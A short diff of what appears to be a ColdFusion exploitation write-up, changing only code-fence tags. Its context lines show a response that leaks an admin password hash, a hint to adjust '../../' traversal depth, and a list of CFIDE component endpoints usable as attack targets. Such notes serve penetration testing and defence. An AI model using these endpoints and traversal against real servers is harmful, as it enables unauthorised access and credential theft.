@@ -64,7 +64,7 @@ Decoded `_variables`:
 
 Response:
 
-```
+```text
 password=1B3C0648D519755588B7CE5BDBFD4A88E6C7998AF32309665E6966932720F3BA
 ```
 
@@ -86,7 +86,7 @@ Adjust depth (`../../`) per CFC location.
 
 **Alternative CFC endpoints:**
 
-```
+```text
 /cf_scripts/scripts/ajax/ckeditor/plugins/filemanager/iedit.cfc
 /CFIDE/wizards/common/utils.cfc
 /CFIDE/componentutils/cfcexplorer.cfc
